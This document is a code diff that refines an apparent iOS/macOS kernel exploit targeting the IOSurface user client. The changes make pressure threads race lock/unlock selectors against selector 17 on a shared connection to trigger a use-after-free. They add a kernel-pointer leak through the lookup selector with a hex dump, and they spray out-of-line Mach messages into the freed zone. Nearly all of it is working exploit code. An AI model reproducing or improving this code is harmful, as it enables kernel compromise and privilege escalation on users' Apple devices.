@@ -33,7 +33,6 @@
 // Global state
 // ============================================================
 static io_connect_t g_iosurface_connect = 0;
-static mach_port_t g_uaf_surface_port = MACH_PORT_NULL;
 static uint32_t g_uaf_surface_id = 0;
 static bool g_uaf_ready = false;
 static uint64_t g_kptr_leak = 0;
@@ -48,11 +47,16 @@ static int g_ool_count = 0;
 #define IOSURFACE_READ_DISPLACEMENT           0x14
 #define IOSURFACE_KPTR_LEAK_OFFSET            0x098
 
-// IOKit selectors (from IOSurface_shared.h / kfd)
-#define IOSURFACE_CREATE_SELECTOR             6
+// IOKit selectors (from IOSurface_shared.h / kfd / multicast_bytecopy)
 #define IOSURFACE_RELEASE_SELECTOR            1
+#define IOSURFACE_LOCK_SELECTOR               2
+#define IOSURFACE_UNLOCK_SELECTOR             3
+#define IOSURFACE_LOOKUP_SELECTOR             4
+#define IOSURFACE_CREATE_SELECTOR             6
 #define IOSURFACE_USECOUNT_SELECTOR           16
 #define IOSURFACE_SET_INDEXED_TS_SELECTOR     33
+
+#define IOSURFACE_LOCK_RESULT_SIZE 0xF60
 
 // ============================================================
 // Open / Close
@@ -103,8 +107,6 @@ typedef struct {
     uint32_t IOSurfaceBytesPerRow;
     uint32_t IOSurfaceAllocSize;
 } IOSurfaceFastCreateArgs;
-
-#define IOSURFACE_LOCK_RESULT_SIZE 0xF60
 
 static uint32_t iosurface_create_fast(io_connect_t connect, uint32_t alloc_size)
 {
@@ -158,19 +160,34 @@ static uint32_t iosurface_get_use_count(io_connect_t connect, uint32_t surface_i
 
 // ============================================================
 // Pressure Thread — creates Lock/Unlock contention on the surface
+// Uses IOConnectCallMethod selectors 2/3 directly on the SAME
+// io_connect_t as sel17, so both paths race through the same
+// UserClient instance. Using the framework IOSurfaceLock() would
+// create a separate connection and never race with sel17.
 // ============================================================
 static volatile int g_pressure_running = 1;
 
+typedef struct {
+    io_connect_t connect;
+    uint32_t surface_id;
+} pressure_ctx_t;
+
 static void *iosurface_uaf_pressure_thread(void *arg)
 {
-    mach_port_t port = (mach_port_t)(uintptr_t)arg;
+    pressure_ctx_t *ctx = (pressure_ctx_t *)arg;
+    uint64_t scalar_in = ctx->surface_id;
+    char lock_out[IOSURFACE_LOCK_RESULT_SIZE];
+    size_t lock_out_sz;
 
     while (g_pressure_running) {
-        IOSurfaceRef surface = IOSurfaceLookupFromMachPort(port);
-        if (!surface) break;
-        IOSurfaceLock(surface, 0, 0);
-        IOSurfaceUnlock(surface, 0, 0);
-        CFRelease(surface);
+        lock_out_sz = sizeof(lock_out);
+        IOConnectCallMethod(ctx->connect, IOSURFACE_LOCK_SELECTOR,
+                            &scalar_in, 1, NULL, 0,
+                            NULL, NULL, lock_out, &lock_out_sz);
+        lock_out_sz = sizeof(lock_out);
+        IOConnectCallMethod(ctx->connect, IOSURFACE_UNLOCK_SELECTOR,
+                            &scalar_in, 1, NULL, 0,
+                            NULL, NULL, lock_out, &lock_out_sz);
     }
 
     return NULL;
@@ -271,6 +288,9 @@ int iosurface_uaf_trigger(void)
     uint32_t baseline = iosurface_get_use_count(g_iosurface_connect, g_uaf_surface_id);
     KREAD_LOG("Baseline useCount = 0x%x (surface_id=0x%x)", baseline, g_uaf_surface_id);
 
+    // Pressure thread context — both sel17 and Lock/Unlock go through g_iosurface_connect
+    pressure_ctx_t pctx = { .connect = g_iosurface_connect, .surface_id = g_uaf_surface_id };
+
     // Multiple race attempts — corruption is probabilistic
     for (int attempt = 0; attempt < 10; attempt++) {
         KREAD_LOG("Race attempt %d/10...", attempt + 1);
@@ -279,8 +299,7 @@ int iosurface_uaf_trigger(void)
         g_pressure_running = 1;
         pthread_t threads[4];
         for (int i = 0; i < 4; i++) {
-            pthread_create(&threads[i], NULL, iosurface_uaf_pressure_thread,
-                           (void *)(uintptr_t)g_uaf_surface_port);
+            pthread_create(&threads[i], NULL, iosurface_uaf_pressure_thread, &pctx);
         }
 
         // Rapid sel17 calls while pressure is active
@@ -320,6 +339,44 @@ int iosurface_uaf_trigger(void)
         usleep(50000);
     }
 
+    // Try to extract kptr via lookup (selector 4) — reads back the
+    // surface object's raw data. After the UAF, offset +0x098 may
+    // contain a stale kernel pointer (CVE doc: "CopyAllValues kread")
+    KREAD_LOG("Trying kptr extraction via lookup (selector 4)...");
+    {
+        uint64_t lookup_in = g_uaf_surface_id;
+        uint8_t lookup_out[IOSURFACE_LOCK_RESULT_SIZE];
+        memset(lookup_out, 0, sizeof(lookup_out));
+        size_t lookup_out_sz = sizeof(lookup_out);
+
+        kern_return_t kr = IOConnectCallMethod(g_iosurface_connect,
+            IOSURFACE_LOOKUP_SELECTOR,
+            &lookup_in, 1, NULL, 0,
+            NULL, NULL, lookup_out, &lookup_out_sz);
+
+        KREAD_LOG("lookup returned 0x%x (output_size=%zu)", kr, lookup_out_sz);
+
+        if (kr == KERN_SUCCESS && lookup_out_sz >= IOSURFACE_KPTR_LEAK_OFFSET + 8) {
+            uint64_t kptr_at_098 = *(uint64_t *)(lookup_out + IOSURFACE_KPTR_LEAK_OFFSET);
+            KREAD_LOG("lookup[+0x098] = 0x%llx", kptr_at_098);
+
+            // Check if it looks like a kernel pointer (0xFFFFFExx_xxxxxxxx range)
+            if ((kptr_at_098 >> 40) == 0xFFFFFE || (kptr_at_098 >> 40) == 0xFFFFFF) {
+                KREAD_LOG("KPTR LEAK from lookup: 0x%llx", kptr_at_098);
+                g_kptr_leak = kptr_at_098;
+            }
+
+            // Dump surrounding bytes for analysis
+            KREAD_LOG("lookup hex dump around +0x090:");
+            for (int d = 0x80; d < 0xD0 && d + 8 <= (int)lookup_out_sz; d += 8) {
+                uint64_t v = *(uint64_t *)(lookup_out + d);
+                if (v != 0) {
+                    KREAD_LOG("  +0x%03x: 0x%016llx", d, v);
+                }
+            }
+        }
+    }
+
     // Also try OOL spray into the zone — covers the case where the race
     // freed an internal allocation and we need to fill it with controlled data
     KREAD_LOG("Spraying OOL messages into zone...");
@@ -356,40 +413,20 @@ int iosurface_uaf_init(void)
         return -1;
     }
 
-    // Create surface via fast path (matches DarkSword pattern)
-    g_uaf_surface_id = iosurface_create_fast(g_iosurface_connect, 0x100);
+    // Create surface via fast path (selectors go through g_iosurface_connect)
+    g_uaf_surface_id = iosurface_create_fast(g_iosurface_connect, 0x4000);
     if (!g_uaf_surface_id) {
-        // Fallback: create via IOSurfaceRef API
-        IOSurfaceRef surface = IOSurfaceCreate((__bridge CFDictionaryRef)@{
-            (__bridge NSString *)kIOSurfaceWidth : @(64),
-            (__bridge NSString *)kIOSurfaceHeight : @(4),
-            (__bridge NSString *)kIOSurfaceBytesPerElement : @(4),
-            (__bridge NSString *)kIOSurfacePixelFormat : @(0x1EA5CACE),
-        });
-        if (!surface) {
-            KREAD_LOG("Failed to create surface");
-            return -1;
-        }
-        g_uaf_surface_port = IOSurfaceCreateMachPort(surface);
-        g_uaf_surface_id = IOSurfaceGetID(surface);
-        CFRelease(surface);
-    } else {
-        // For fast path, also get Mach port for pressure threads
-        IOSurfaceRef surface = IOSurfaceCreate((__bridge CFDictionaryRef)@{
-            (__bridge NSString *)kIOSurfaceWidth : @(64),
-            (__bridge NSString *)kIOSurfaceHeight : @(4),
-            (__bridge NSString *)kIOSurfaceBytesPerElement : @(4),
-            (__bridge NSString *)kIOSurfacePixelFormat : @(0x1EA5CACE),
-        });
-        if (surface) {
-            g_uaf_surface_port = IOSurfaceCreateMachPort(surface);
-            CFRelease(surface);
-        }
+        KREAD_LOG("Fast path failed, retrying with different alloc_size");
+        g_uaf_surface_id = iosurface_create_fast(g_iosurface_connect, 0x100);
+    }
+    if (!g_uaf_surface_id) {
+        KREAD_LOG("Failed to create surface");
+        return -1;
     }
 
     uint32_t uc = iosurface_get_use_count(g_iosurface_connect, g_uaf_surface_id);
-    KREAD_LOG("Surface created (id=0x%x, useCount=0x%x, port=0x%x)",
-              g_uaf_surface_id, uc, g_uaf_surface_port);
+    KREAD_LOG("Surface created (id=0x%x, useCount=0x%x, connect=0x%x)",
+              g_uaf_surface_id, uc, g_iosurface_connect);
     return 0;
 }
 
@@ -399,12 +436,6 @@ int iosurface_uaf_init(void)
 void iosurface_uaf_cleanup(void)
 {
     iosurface_ool_spray_release();
-
-    if (g_uaf_surface_port) {
-        mach_port_deallocate(mach_task_self(), g_uaf_surface_port);
-        g_uaf_surface_port = MACH_PORT_NULL;
-    }
-
     iosurface_uaf_close_connect();
     g_uaf_ready = false;
     g_kptr_leak = 0;
